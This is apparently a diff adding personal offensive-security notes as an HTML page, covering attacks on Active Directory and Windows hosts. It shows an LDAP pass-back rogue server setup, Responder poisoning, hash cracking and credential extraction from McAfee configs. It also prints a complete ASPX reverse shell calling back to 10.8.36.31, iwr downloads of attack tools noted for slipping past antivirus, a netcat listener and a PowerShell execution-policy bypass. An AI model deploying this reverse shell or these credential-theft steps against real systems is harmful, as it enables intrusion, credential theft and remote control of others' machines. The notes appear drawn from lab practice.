+        print (&quot;ntlm_passwordspray.py -u &lt;userfile&gt; -f &lt;fqdn&gt; -p &lt;password&gt; -a &lt;attackurl&gt;&quot;)
+        sys.exit(2)
+
+
+
+if __name__ == &quot;__main__&quot;:
+    main(sys.argv[1:])
+</code></pre>
+<ul>
+<li>Syntax-:</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/52714f8e-8a3a-434a-94cf-681784bf70de" alt="image"></p>
+<h3 id="ldap-bind-credentials">LDAP Bind Credentials</h3>
+<ul>
+<li>
+<p>LDAP auth is similar to NTLM AYTH,the application directly verifies the user's crenetials.The application has a set of creds that it uses to verify the AD user's creds.Although, non-microsoft applications that integrates wuth AD uses it. e.g</p>
+</li>
+<li>
+<p>Gitlab</p>
+</li>
+<li>
+<p>Jenkins</p>
+</li>
+<li>
+<p>Custom-developed web applications</p>
+</li>
+<li>
+<p>Printers</p>
+</li>
+<li>
+<p>Vpns</p>
+</li>
+<li>
+<p>If this services are exposed to the internet,the same attacks leveraged on NTLM can be applied.Although, it opens up an additional attack to to grab the credentials to gain authenticated access to AD.</p>
+</li>
+<li>
+<p>Authentication process</p>
+</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/f13bbc4b-c220-4018-9115-d3840e6b9590" alt="image"></p>
+<h3 id="ldap-pass-back-attacks">LDAP Pass-back Attacks</h3>
+<ul>
+<li>
+<p>LDAP Pass-back attacks can be performed when we gain access to a device's configuration where the LDAP parameters are specified. This can be, for example, the web interface of a network printer. Usually, the credentials for these interfaces are kept to the default ones, such as admin:admin or admin:password. Here, we won't be able to directly extract the LDAP credentials since the password is usually hidden. However, we can alter the LDAP configuration, such as the IP or hostname of the LDAP server. In an LDAP Pass-back attack, we can modify this IP to our IP and then test the LDAP configuration, which will force the device to attempt LDAP authentication to our rogue device. We can intercept this authentication attempt to recover the LDAP credentials.</p>
+</li>
+<li>
+<p>Netcat cannot be used to grab the creds.We need to create a rogue server.</p>
+</li>
+<li>
+<p>Use binary slapd to create a rogue server.TO install,use</p>
+</li>
+</ul>
+<pre><code class="language-bash">sudo apt-get update &amp;&amp; sudo apt-get -y install slapd ldap-utils &amp;&amp; sudo systemctl enable slapd
+#You will however have to configure your own rogue LDAP server on the AttackBox as well. We will start by reconfiguring the LDAP server using the following command:
+sudo dpkg-reconfigure -p low slapd
+</code></pre>
+<ul>
+<li>Config process,use</li>
+</ul>
+<p><code>sudo dpkg-reconfigure -p low slapd</code></p>
+<ul>
+<li>Follow the process below</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/f28c0ec8-fb39-45ce-8d20-03ad15f07d9d" alt="image"></p>
+<p><img src="https://github.com/user-attachments/assets/b7d6542b-f161-46cc-8f4e-3d64da7ccfa8" alt="image"></p>
+<p><img src="https://github.com/user-attachments/assets/4f0a82ca-ee0b-4fb8-8b8e-fb7e09988dd2" alt="image"></p>
+<p><img src="https://github.com/user-attachments/assets/5964b8e8-cf73-43a9-b84d-b86d70d214e2" alt="image"></p>
+<p><img src="https://github.com/user-attachments/assets/7123846c-7ba5-40f1-8093-663a87f570ae" alt="image"></p>
+<p><img src="https://github.com/user-attachments/assets/3188414d-c7d1-4dea-b554-53f0238d29c3" alt="image"></p>
+<ul>
+<li>Set the server to recieve plain LOGIN credentials with an <code>ldif</code> file.</li>
+</ul>
+<pre><code class="language-ldif">#olcSaslSecProps.ldif
+dn: cn=config
+replace: olcSaslSecProps
+olcSaslSecProps: noanonymous,minssf=0,passcred
+</code></pre>
+<ul>
+<li>
+<p>Config meaning</p>
+<p>olcSaslSecProps: Specifies the SASL security properties
+noanonymous: Disables mechanisms that support anonymous login
+minssf: Specifies the minimum acceptable security strength with 0, meaning no protection.</p>
+</li>
+<li>
+<p>Path up the server with the command below</p>
+<pre><code>sudo ldapmodify -Y EXTERNAL -H ldapi:// -f ./olcSaslSecProps.ldif &amp;&amp; sudo service slapd restart
+</code></pre>
+</li>
+<li>
+<p>Verify the credentials settings with</p>
+<pre><code>ldapsearch -H ldap:// -x -LLL -s base -b &quot;&quot; supportedSASLMechanisms
+</code></pre>
+</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/2d76c37b-99d3-4c62-80b0-f98834e167f3" alt="image"></p>
+<ul>
+<li>Now, use <code>tcpdump</code> to  sniff packets</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/a2b0fb03-ce71-457c-8140-22a5b489e59e" alt="image"></p>
+<p><img src="https://github.com/user-attachments/assets/f904eee5-b731-4bb1-a108-e3d31d78258f" alt="image"></p>
+<h3 id="authentication-relays">AUTHENTICATION RELAYS</h3>
+<h3 id="netntlm-authentication-over-smb">NETNTLM AUTHENTICATION OVER SMB</h3>
+<ul>
+<li>
+<p>Server Messsage Block allow users to communicate with a server via file shares.In networks that use Microsoft AD, SMB governs everything from inter-network file-sharing to remote administration. Even the &quot;out of paper&quot; alert your computer receives when you try to print a document is the work of the SMB protocol.</p>
+</li>
+<li>
+<p>However, the security of earlier versions of the SMB protocol was deemed insufficient. Several vulnerabilities and exploits were discovered that could be leveraged to recover credentials or even gain code execution on devices. Although some of these vulnerabilities were resolved in newer versions of the protocol, often organisations do not enforce the use of more recent versions since legacy systems do not support them. We will be looking at two different exploits for NetNTLM authentication with SMB:</p>
+<ul>
+<li>Since the NTLM Challenges can be intercepted, we can use offline cracking techniques to recover the password associated with the NTLM Challenge. However, this cracking process is significantly slower than cracking NTLM hashes directly.</li>
+<li>We can use our rogue device to stage a man in the middle attack, relaying the SMB authentication between the client and server, which will provide us with an active authenticated session and access to the target server.</li>
+</ul>
+</li>
+</ul>
+<h3 id="using-responder-to-poison-link-local-multicast-name-resolution-llmnr-netbios-name-service-nbt-ns-and-web-proxy-auto-discovery-wpad-requests-that-are-detected">Using Responder to poison  Link-Local Multicast Name Resolution (LLMNR),  NetBIOS Name Service (NBT-NS), and Web Proxy Auto-Discovery (WPAD) requests that are detected</h3>
+<ul>
+<li>
+<p>Responder allows us to perform Man-in-the-Middle attacks by poisoning the responses during NetNTLM authentication, tricking the client into talking to you instead of the actual server they wanted to connect to.On a real LAN, Responder will attempt to poison any  Link-Local Multicast Name Resolution (LLMNR),  NetBIOS Name Service (NBT-NS), and Web Proxy Auto-Discovery (WPAD) requests that are detected. On large Windows networks, these protocols allow hosts to perform their own local DNS resolution for all hosts on the same local network. Rather than overburdening network resources such as the DNS servers, hosts can first attempt to determine if the host they are looking for is on the same local network by sending out LLMNR requests and seeing if any hosts respond. However, Responder will actively listen to the requests and send poisoned responses telling the requesting host that our IP is associated with the requested hostname. By poisoning these requests, Responder attempts to force the client to connect to our AttackBox. In the same line, it starts to host several servers such as SMB, HTTP, SQL, and others to capture these requests and force authentication.</p>
+</li>
+<li>
+<p>Using responder requires syntax `sudo responder -i <interface></p>
+</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/edbdcdfd-1a24-428c-af2f-8f34572cefdc" alt="image"></p>
+<ul>
+<li>If the responder triggers any error,try to stop the service running on that port</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/36be688c-7b4b-4425-bddb-8f5b58327510" alt="image"></p>
+<ul>
+<li>Use one liner <code>ss --udp --tcp --listen --process</code> to spot ports running</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/21ff839b-a6f9-4b6f-b51e-128b267be9ea" alt="image"></p>
+<ul>
+<li>Use hashcat to crack the NTLM hash or john</li>
+</ul>
+<p><code>hashcat -m 5600 &lt;hash file&gt; &lt;password file&gt; --force</code></p>
+<p><img src="https://github.com/user-attachments/assets/258289b9-b6c4-46a9-a8ca-2da81d15c0ed" alt="image"></p>
+<h3 id="microsoft-development-toolkits">MICROSOFT DEVELOPMENT TOOLKITS</h3>
+<ul>
+<li>Large organisations need tools to deploy and manage the infrastructure of the estate. In massive organisations, you can't have your IT personnel using DVDs or even USB Flash drives running around installing software on every single machine. Luckily, Microsoft already provides the tools required to manage the estate. However, we can exploit misconfigurations in these tools to also breach AD.</li>
+</ul>
+<h3 id="pxe-boot">PXE BOOT</h3>
+<ul>
+<li>Organizations use PXE boot to allow new devices that are connected to the network to load and install the OS directly over a network connection. MDT can be used to create, manage, and host PXE boot images. PXE boot is usually integrated with DHCP, which means that if DHCP assigns an IP lease, the host is allowed to request the PXE boot image and start the network OS installation process. The communication flow is shown in the diagram below:</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/5c82863a-3ffb-4d5c-99e4-8e7454f54769" alt="image"></p>
+<ul>
+<li>
+<p>The boot image can be received over tftp</p>
+</li>
+<li>
+<p>Once the process is performed, the client will use a TFTP connection to download the PXE boot image. We can exploit the PXE boot image for two different purposes:</p>
+<ul>
+<li>Inject a privilege escalation vector, such as a Local Administrator account, to gain Administrative access to the OS once the PXE boot has been completed.</li>
+<li>Perform password scraping attacks to recover AD credentials used during the install.</li>
+</ul>
+</li>
+</ul>
+<h3 id="credentials-in-configuration-files">Credentials in Configuration files</h3>
+<ul>
+<li>The target in this scenario is a Mcafee's database</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/86b81975-8f82-4318-bc75-2399d82eeb75" alt="image"></p>
+<ul>
+<li>
+<p>Copy to your host machine with scp <code>secure copy</code></p>
+<p><code>scp &lt;user&gt;@&lt;host&gt;:&lt;c:\&lt;file&gt;&gt; </code></p>
+</li>
+<li>
+<p>Using sqlite3 to check user values, use <code>.open &lt;db_name&gt;</code> to open a db</p>
+</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/10ee983e-2e90-4dfb-9df5-e1eaaf7ecfa9" alt="image"></p>
+<ul>
+<li>Crack the encrypted password string with this <a target="_blank" rel="noopener" href="https://github.com/funoverip/mcafee-sitelist-pwd-decryption">tool</a></li>
+</ul>
+<p>Usage-:<code>python mcafee_sitelist_pwd_decrypt.py &lt;string&gt;</code></p>
+<p><img src="https://github.com/user-attachments/assets/4b4f732e-4862-4678-915e-c1bc0ae2e58b" alt="image"></p>
+<hr>
+<h3 id="sysinternal-utilties">SYSINTERNAL utilties</h3>
+<hr>
+<ul>
+<li>Sysinternal troubleshooting utilities</li>
+<li><a target="_blank" rel="noopener" href="https://learn.microsoft.com/en-us/sysinternals/downloads/sysinternals-suite">Link</a></li>
+</ul>
+<hr>
+<h3 id="fixing-get-appxpackage-not-installed-error">Fixing Get-AppxPackage not installed Error</h3>
+<hr>
+<ul>
+<li>You have to import first with this command in an Admistrator prompt [<code>powershell start pwsh -v runAs</code>]</li>
+</ul>
+<pre><code class="language-powershell"> Import-Module Appx -UseWinPS
+</code></pre>
+<hr>
+<h3 id="reference-2">Reference</h3>
+<hr>
+<ul>
+<li><a target="_blank" rel="noopener" href="https://superuser.com/questions/1456837/powershell-get-appxpackage-not-working">Stack Overflow</a></li>
+</ul>
+<hr>
+<h3 id="copying-files-with-powershell-iwr">Copying files with powershell <code>iwr</code></h3>
+<hr>
+<ul>
+<li>Powershell <code>iwr</code></li>
+</ul>
+<pre><code class="language-pwsh">iwr -uri http://x.x.x.x/winpeas.exe -Outfile winpeas.exe
+</code></pre>
+<hr>
+<h3 id="service-binary-hijacking">Service Binary Hijacking</h3>
+<hr>
+<hr>
+<h3 id="asp-reverse-shell">Asp Reverse shell</h3>
+<hr>
+<ul>
+<li>Example-:</li>
+</ul>
+<pre><code class="language-aspx">&lt;%@ Page Language=&quot;C#&quot; %&gt;
+&lt;%@ Import Namespace=&quot;System.Runtime.InteropServices&quot; %&gt;
+&lt;%@ Import Namespace=&quot;System.Net&quot; %&gt;
+&lt;%@ Import Namespace=&quot;System.Net.Sockets&quot; %&gt;
+&lt;%@ Import Namespace=&quot;System.Security.Principal&quot; %&gt;
+&lt;%@ Import Namespace=&quot;System.Data.SqlClient&quot; %&gt;
+&lt;script runat=&quot;server&quot;&gt;
+//Original shell post: https://www.darknet.org.uk/2014/12/insomniashell-asp-net-reverse-shell-bind-shell/
+//Download link: https://www.darknet.org.uk/content/files/InsomniaShell.zip
+    
+        protected void Page_Load(object sender, EventArgs e)
+    {
+            String host = &quot;10.8.36.31&quot;; //CHANGE THIS
+            int port = 80; ////CHANGE THIS
+                
+        CallbackShell(host, port);
+    }
+
+    [StructLayout(LayoutKind.Sequential)]
+    public struct STARTUPINFO
+    {
+        public int cb;
+        public String lpReserved;
+        public String lpDesktop;
+        public String lpTitle;
+        public uint dwX;
+        public uint dwY;
+        public uint dwXSize;
+        public uint dwYSize;
+        public uint dwXCountChars;
+        public uint dwYCountChars;
+        public uint dwFillAttribute;
+        public uint dwFlags;
+        public short wShowWindow;
+        public short cbReserved2;
+        public IntPtr lpReserved2;
+        public IntPtr hStdInput;
+        public IntPtr hStdOutput;
+        public IntPtr hStdError;
+    }
+
+    [StructLayout(LayoutKind.Sequential)]
+    public struct PROCESS_INFORMATION
+    {
+        public IntPtr hProcess;
+        public IntPtr hThread;
+        public uint dwProcessId;
+        public uint dwThreadId;
+    }
+
+    [StructLayout(LayoutKind.Sequential)]
+    public struct SECURITY_ATTRIBUTES
+    {
+        public int Length;
+        public IntPtr lpSecurityDescriptor;
+        public bool bInheritHandle;
+    }
+    
+    
+    [DllImport(&quot;kernel32.dll&quot;)]
+    static extern bool CreateProcess(string lpApplicationName,
+       string lpCommandLine, ref SECURITY_ATTRIBUTES lpProcessAttributes,
+       ref SECURITY_ATTRIBUTES lpThreadAttributes, bool bInheritHandles,
+       uint dwCreationFlags, IntPtr lpEnvironment, string lpCurrentDirectory,
+       [In] ref STARTUPINFO lpStartupInfo,
+       out PROCESS_INFORMATION lpProcessInformation);
+
+    public static uint INFINITE = 0xFFFFFFFF;
+    
+    [DllImport(&quot;kernel32&quot;, SetLastError = true, ExactSpelling = true)]
+    internal static extern Int32 WaitForSingleObject(IntPtr handle, Int32 milliseconds);
+
+    internal struct sockaddr_in
+    {
+        public short sin_family;
+        public short sin_port;
+        public int sin_addr;
+        public long sin_zero;
+    }
+
+    [DllImport(&quot;kernel32.dll&quot;)]
+    static extern IntPtr GetStdHandle(int nStdHandle);
+
+    [DllImport(&quot;kernel32.dll&quot;)]
+    static extern bool SetStdHandle(int nStdHandle, IntPtr hHandle);
+
+    public const int STD_INPUT_HANDLE = -10;
+    public const int STD_OUTPUT_HANDLE = -11;
+    public const int STD_ERROR_HANDLE = -12;
+    
+    [DllImport(&quot;kernel32&quot;)]
+    static extern bool AllocConsole();
+
+
+    [DllImport(&quot;WS2_32.dll&quot;, CharSet = CharSet.Ansi, SetLastError = true)]
+    internal static extern IntPtr WSASocket([In] AddressFamily addressFamily,
+                                            [In] SocketType socketType,
+                                            [In] ProtocolType protocolType,
+                                            [In] IntPtr protocolInfo, 
+                                            [In] uint group,
+                                            [In] int flags
+                                            );
+
+    [DllImport(&quot;WS2_32.dll&quot;, CharSet = CharSet.Ansi, SetLastError = true)]
+    internal static extern int inet_addr([In] string cp);
+    [DllImport(&quot;ws2_32.dll&quot;)]
+    private static extern string inet_ntoa(uint ip);
+
+    [DllImport(&quot;ws2_32.dll&quot;)]
+    private static extern uint htonl(uint ip);
+    
+    [DllImport(&quot;ws2_32.dll&quot;)]
+    private static extern uint ntohl(uint ip);
+    
+    [DllImport(&quot;ws2_32.dll&quot;)]
+    private static extern ushort htons(ushort ip);
+    
+    [DllImport(&quot;ws2_32.dll&quot;)]
+    private static extern ushort ntohs(ushort ip);   
+
+    
+   [DllImport(&quot;WS2_32.dll&quot;, CharSet=CharSet.Ansi, SetLastError=true)]
+   internal static extern int connect([In] IntPtr socketHandle,[In] ref sockaddr_in socketAddress,[In] int socketAddressSize);
+
+    [DllImport(&quot;WS2_32.dll&quot;, CharSet = CharSet.Ansi, SetLastError = true)]
+   internal static extern int send(
+                                [In] IntPtr socketHandle,
+                                [In] byte[] pinnedBuffer,
+                                [In] int len,
+                                [In] SocketFlags socketFlags
+                                );
+
+    [DllImport(&quot;WS2_32.dll&quot;, CharSet = CharSet.Ansi, SetLastError = true)]
+   internal static extern int recv(
+                                [In] IntPtr socketHandle,
+                                [In] IntPtr pinnedBuffer,
+                                [In] int len,
+                                [In] SocketFlags socketFlags
+                                );
+
+    [DllImport(&quot;WS2_32.dll&quot;, CharSet = CharSet.Ansi, SetLastError = true)]
+   internal static extern int closesocket(
+                                       [In] IntPtr socketHandle
+                                       );
+
+    [DllImport(&quot;WS2_32.dll&quot;, CharSet = CharSet.Ansi, SetLastError = true)]
+   internal static extern IntPtr accept(
+                                  [In] IntPtr socketHandle,
+                                  [In, Out] ref sockaddr_in socketAddress,
+                                  [In, Out] ref int socketAddressSize
+                                  );
+
+    [DllImport(&quot;WS2_32.dll&quot;, CharSet = CharSet.Ansi, SetLastError = true)]
+   internal static extern int listen(
+                                  [In] IntPtr socketHandle,
+                                  [In] int backlog
+                                  );
+
+    [DllImport(&quot;WS2_32.dll&quot;, CharSet = CharSet.Ansi, SetLastError = true)]
+   internal static extern int bind(
+                                [In] IntPtr socketHandle,
+                                [In] ref sockaddr_in  socketAddress,
+                                [In] int socketAddressSize
+                                );
+
+
+   public enum TOKEN_INFORMATION_CLASS
+   {
+       TokenUser = 1,
+       TokenGroups,
+       TokenPrivileges,
+       TokenOwner,
+       TokenPrimaryGroup,
+       TokenDefaultDacl,
+       TokenSource,
+       TokenType,
+       TokenImpersonationLevel,
+       TokenStatistics,
+       TokenRestrictedSids,
+       TokenSessionId
+   }
+
+   [DllImport(&quot;advapi32&quot;, CharSet = CharSet.Auto)]
+   public static extern bool GetTokenInformation(
+       IntPtr hToken,
+       TOKEN_INFORMATION_CLASS tokenInfoClass,
+       IntPtr TokenInformation,
+       int tokeInfoLength,
+       ref int reqLength);
+
+   public enum TOKEN_TYPE
+   {
+       TokenPrimary = 1,
+       TokenImpersonation
+   }
+
+   public enum SECURITY_IMPERSONATION_LEVEL
+   {
+       SecurityAnonymous,
+       SecurityIdentification,
+       SecurityImpersonation,
+       SecurityDelegation
+   }
+
+   
+   [DllImport(&quot;advapi32.dll&quot;, EntryPoint = &quot;CreateProcessAsUser&quot;, SetLastError = true, CharSet = CharSet.Ansi, CallingConvention = CallingConvention.StdCall)]
+   public extern static bool CreateProcessAsUser(IntPtr hToken, String lpApplicationName, String lpCommandLine, ref SECURITY_ATTRIBUTES lpProcessAttributes,
+       ref SECURITY_ATTRIBUTES lpThreadAttributes, bool bInheritHandle, int dwCreationFlags, IntPtr lpEnvironment,
+       String lpCurrentDirectory, ref STARTUPINFO lpStartupInfo, out PROCESS_INFORMATION lpProcessInformation);
+
+   [DllImport(&quot;advapi32.dll&quot;, EntryPoint = &quot;DuplicateTokenEx&quot;)]
+   public extern static bool DuplicateTokenEx(IntPtr ExistingTokenHandle, uint dwDesiredAccess,
+       ref SECURITY_ATTRIBUTES lpThreadAttributes, SECURITY_IMPERSONATION_LEVEL ImpersonationLeve, TOKEN_TYPE TokenType,
+       ref IntPtr DuplicateTokenHandle);
+
+   
+
+   const int ERROR_NO_MORE_ITEMS = 259;
+
+   [StructLayout(LayoutKind.Sequential)]
+   struct TOKEN_USER
+   {
+       public _SID_AND_ATTRIBUTES User;
+   }
+
+   [StructLayout(LayoutKind.Sequential)]
+   public struct _SID_AND_ATTRIBUTES
+   {
+       public IntPtr Sid;
+       public int Attributes;
+   }
+
+   [DllImport(&quot;advapi32&quot;, CharSet = CharSet.Auto)]
+   public extern static bool LookupAccountSid
+   (
+       [In, MarshalAs(UnmanagedType.LPTStr)] string lpSystemName,
+       IntPtr pSid,
+       StringBuilder Account,
+       ref int cbName,
+       StringBuilder DomainName,
+       ref int cbDomainName,
+       ref int peUse 
+
+   );
+
+   [DllImport(&quot;advapi32&quot;, CharSet = CharSet.Auto)]
+   public extern static bool ConvertSidToStringSid(
+       IntPtr pSID,
+       [In, Out, MarshalAs(UnmanagedType.LPTStr)] ref string pStringSid);
+
+
+   [DllImport(&quot;kernel32.dll&quot;, SetLastError = true)]
+   public static extern bool CloseHandle(
+       IntPtr hHandle);
+
+   [DllImport(&quot;kernel32.dll&quot;, SetLastError = true)]
+   public static extern IntPtr OpenProcess(ProcessAccessFlags dwDesiredAccess, [MarshalAs(UnmanagedType.Bool)] bool bInheritHandle, uint dwProcessId);
+   [Flags]
+   public enum ProcessAccessFlags : uint
+   {
+       All = 0x001F0FFF,
+       Terminate = 0x00000001,
+       CreateThread = 0x00000002,
+       VMOperation = 0x00000008,
+       VMRead = 0x00000010,
+       VMWrite = 0x00000020,
+       DupHandle = 0x00000040,
+       SetInformation = 0x00000200,
+       QueryInformation = 0x00000400,
+       Synchronize = 0x00100000
+   }
+
+   [DllImport(&quot;kernel32.dll&quot;)]
+   static extern IntPtr GetCurrentProcess();
+
+   [DllImport(&quot;kernel32.dll&quot;)]
+   extern static IntPtr GetCurrentThread();
+
+
+   [DllImport(&quot;kernel32.dll&quot;, SetLastError = true)]
+   [return: MarshalAs(UnmanagedType.Bool)]
+   static extern bool DuplicateHandle(IntPtr hSourceProcessHandle,
+      IntPtr hSourceHandle, IntPtr hTargetProcessHandle, out IntPtr lpTargetHandle,
+      uint dwDesiredAccess, [MarshalAs(UnmanagedType.Bool)] bool bInheritHandle, uint dwOptions);
+
+    [DllImport(&quot;psapi.dll&quot;, SetLastError = true)]
+    public static extern bool EnumProcessModules(IntPtr hProcess,
+    [MarshalAs(UnmanagedType.LPArray, ArraySubType = UnmanagedType.U4)] [In][Out] uint[] lphModule,
+    uint cb,
+    [MarshalAs(UnmanagedType.U4)] out uint lpcbNeeded);
+
+    [DllImport(&quot;psapi.dll&quot;)]
+    static extern uint GetModuleBaseName(IntPtr hProcess, uint hModule, StringBuilder lpBaseName, uint nSize);
+
+    public const uint PIPE_ACCESS_OUTBOUND = 0x00000002;
+    public const uint PIPE_ACCESS_DUPLEX = 0x00000003;
+    public const uint PIPE_ACCESS_INBOUND = 0x00000001;
+    public const uint PIPE_WAIT = 0x00000000;
+    public const uint PIPE_NOWAIT = 0x00000001;
+    public const uint PIPE_READMODE_BYTE = 0x00000000;
+    public const uint PIPE_READMODE_MESSAGE = 0x00000002;
+    public const uint PIPE_TYPE_BYTE = 0x00000000;
+    public const uint PIPE_TYPE_MESSAGE = 0x00000004;
+    public const uint PIPE_CLIENT_END = 0x00000000;
+    public const uint PIPE_SERVER_END = 0x00000001;
+    public const uint PIPE_UNLIMITED_INSTANCES = 255;
+
+    public const uint NMPWAIT_WAIT_FOREVER = 0xffffffff;
+    public const uint NMPWAIT_NOWAIT = 0x00000001;
+    public const uint NMPWAIT_USE_DEFAULT_WAIT = 0x00000000;
+
+    public const uint GENERIC_READ = (0x80000000);
+    public const uint GENERIC_WRITE = (0x40000000);
+    public const uint GENERIC_EXECUTE = (0x20000000);
+    public const uint GENERIC_ALL = (0x10000000);
+
+    public const uint CREATE_NEW = 1;
+    public const uint CREATE_ALWAYS = 2;
+    public const uint OPEN_EXISTING = 3;
+    public const uint OPEN_ALWAYS = 4;
+    public const uint TRUNCATE_EXISTING = 5;
+
+    public const int INVALID_HANDLE_VALUE = -1;
+
+    public const ulong ERROR_SUCCESS = 0;
+    public const ulong ERROR_CANNOT_CONNECT_TO_PIPE = 2;
+    public const ulong ERROR_PIPE_BUSY = 231;
+    public const ulong ERROR_NO_DATA = 232;
+    public const ulong ERROR_PIPE_NOT_CONNECTED = 233;
+    public const ulong ERROR_MORE_DATA = 234;
+    public const ulong ERROR_PIPE_CONNECTED = 535;
+    public const ulong ERROR_PIPE_LISTENING = 536;
+
+    [DllImport(&quot;kernel32.dll&quot;, SetLastError = true)]
+    public static extern IntPtr CreateNamedPipe(
+        String lpName,
+        uint dwOpenMode,
+        uint dwPipeMode,
+        uint nMaxInstances,
+        uint nOutBufferSize,
+        uint nInBufferSize,
+        uint nDefaultTimeOut,
+        IntPtr pipeSecurityDescriptor
+        );
+
+    [DllImport(&quot;kernel32.dll&quot;, SetLastError = true)]
+    public static extern bool ConnectNamedPipe(
+        IntPtr hHandle,
+        uint lpOverlapped
+        );
+
+    [DllImport(&quot;Advapi32.dll&quot;, SetLastError = true)]
+    public static extern bool ImpersonateNamedPipeClient(
+        IntPtr hHandle);
+
+    [DllImport(&quot;kernel32.dll&quot;, SetLastError = true)]
+    public static extern bool GetNamedPipeHandleState(
+        IntPtr hHandle,
+        IntPtr lpState,
+        IntPtr lpCurInstances,
+        IntPtr lpMaxCollectionCount,
+        IntPtr lpCollectDataTimeout,
+        StringBuilder lpUserName,
+        int nMaxUserNameSize
+        );
+ 
+    protected void CallbackShell(string server, int port)
+    {
+
+        string request = &quot;Spawn Shell...\n&quot;;
+        Byte[] bytesSent = Encoding.ASCII.GetBytes(request);
+
+        IntPtr oursocket = IntPtr.Zero;
+        
+        sockaddr_in socketinfo;
+        oursocket = WSASocket(AddressFamily.InterNetwork,SocketType.Stream,ProtocolType.IP, IntPtr.Zero, 0, 0);
+        socketinfo = new sockaddr_in();
+        socketinfo.sin_family = (short) AddressFamily.InterNetwork;
+        socketinfo.sin_addr = inet_addr(server);
+        socketinfo.sin_port = (short) htons((ushort)port);
+        connect(oursocket, ref socketinfo, Marshal.SizeOf(socketinfo));
+        send(oursocket, bytesSent, request.Length, 0);
+        SpawnProcessAsPriv(oursocket);
+        closesocket(oursocket);
+    }
+
+    protected void SpawnProcess(IntPtr oursocket)
+    {
+        bool retValue;
+        string Application = Environment.GetEnvironmentVariable(&quot;comspec&quot;); 
+        PROCESS_INFORMATION pInfo = new PROCESS_INFORMATION();
+        STARTUPINFO sInfo = new STARTUPINFO();
+        SECURITY_ATTRIBUTES pSec = new SECURITY_ATTRIBUTES();
+        pSec.Length = Marshal.SizeOf(pSec);
+        sInfo.dwFlags = 0x00000101;
+        sInfo.hStdInput = oursocket;
+        sInfo.hStdOutput = oursocket;
+        sInfo.hStdError = oursocket;
+        retValue = CreateProcess(Application, &quot;&quot;, ref pSec, ref pSec, true, 0, IntPtr.Zero, null, ref sInfo, out pInfo);
+        WaitForSingleObject(pInfo.hProcess, (int)INFINITE);
+    }
+
+    protected void SpawnProcessAsPriv(IntPtr oursocket)
+    {
+        bool retValue;
+        string Application = Environment.GetEnvironmentVariable(&quot;comspec&quot;); 
+        PROCESS_INFORMATION pInfo = new PROCESS_INFORMATION();
+        STARTUPINFO sInfo = new STARTUPINFO();
+        SECURITY_ATTRIBUTES pSec = new SECURITY_ATTRIBUTES();
+        pSec.Length = Marshal.SizeOf(pSec);
+        sInfo.dwFlags = 0x00000101; 
+        IntPtr DupeToken = new IntPtr(0);
+        sInfo.hStdInput = oursocket;
+        sInfo.hStdOutput = oursocket;
+        sInfo.hStdError = oursocket;
+        if (DupeToken == IntPtr.Zero)
+            retValue = CreateProcess(Application, &quot;&quot;, ref pSec, ref pSec, true, 0, IntPtr.Zero, null, ref sInfo, out pInfo);
+        else
+            retValue = CreateProcessAsUser(DupeToken, Application, &quot;&quot;, ref pSec, ref pSec, true, 0, IntPtr.Zero, null, ref sInfo, out pInfo);
+        WaitForSingleObject(pInfo.hProcess, (int)INFINITE);
+        CloseHandle(DupeToken);
+    }
+    &lt;/script&gt;
+</code></pre>
+<hr>
+<h3 id="weirdstuff">Weirdstuff</h3>
+<hr>
+<ul>
+<li><code>Certutil</code> gets filtered by AV while <code>iwr</code> doesn't get bypassed.</li>
+</ul>
+<pre><code class="language-powershell">iwr http://10.8.36.31:8002/PrintSpoofer64.exe -Outfile C:\Users\Bob\Desktop\PrintSpoofer64.exe
+</code></pre>
+<hr>
+<h3 id="seimpersonate-privilege-exploitation-with-printspoofer">SEIMPERSONATE privilege exploitation with printspoofer</h3>
+<hr>
+<ul>
+<li>
+<p>An account that has the SeImpersonate privilege enabled has the ability to impersonate another client after authentication. This means that this privilege allows the account to impersonate other accounts, so long as they have authenticated. Whenever a user authenticates to a host, a token (logon sessions inside the LSASS process) resides on the system until the next restart.</p>
+</li>
+<li>
+<p>Exploit <a target="_blank" rel="noopener" href="https://github.com/itm4n/PrintSpoofer">link</a>-:</p>
+</li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/b395626c-692b-4164-8d29-5a96b42d3795" alt="image"></p>
+<hr>
+<h3 id="interactive-shell-with-rlwrap">Interactive shell with rlwrap</h3>
+<hr>
+<ul>
+<li>Use <code>sudo rlwrap -cAr nc -nlvp 1337</code></li>
+</ul>
+<p><img src="https://github.com/user-attachments/assets/eeeb1cc2-71ed-420e-9386-9007deaf600b" alt="image"></p>
+<hr>
+<h3 id="post-exploitation">Post Exploitation</h3>
+<hr>
+<ul>
+<li>Bypass powershell execution policy with-:</li>
+</ul>
+<pre><code class="language-powershell">powershell -ep bypass
+</code></pre>
+<ul>
+<li>Start powerview with</li>
+</ul>
+<pre><code class="language-powershell">Import-Module .\PowerView.ps1
+</code></pre>
+<ul>
+<li>Enumerate the domain user with-:</li>
+</ul>
+<pre><code class="language-powershell">Get-NetUser | select cn
+</code></pre>
+<p><img src="https://github.com/user-attachments/assets/59a719fa-b85f-47c0-80c5-2b9c9e18d4c0" alt="image"></p>
+<ul>
+<li>Enumerate Domain groups</li>
+</ul>
+<pre><code class="language-powershell">Get-NetGroup -GroupName *admin*
+</code></pre>
+<p><img src="https://github.com/user-attachments/assets/2c352812-a69f-40d4-a196-66a482331f96" alt="image"></p>
+<ul>
+<li>
+<p>Enumerating more, use <a target="_blank" rel="noopener" href="https://gist.github.com/HarmJ0y/184f9822b195c52dd50c379ed3117993">cheatsheet</a> and <a target="_blank" rel="noopener" href="https://www.hackingarticles.in/active-directory-enumeration-powerview/">here</a></p>
+</li>
+<li>
+<p>Enumerating shares in AD-:</p>
+</li>
+</ul>
+<pre><code>Invoke-ShareFinder
+</code></pre>
+<p><img src="https://github.com/user-attachments/assets/8efc7b0a-13b5-4dfe-acfe-0c4fc641a6c1" alt="image"></p>
+<ul>
+<li>Enumerating the machines os on AD-:</li>
+</ul>
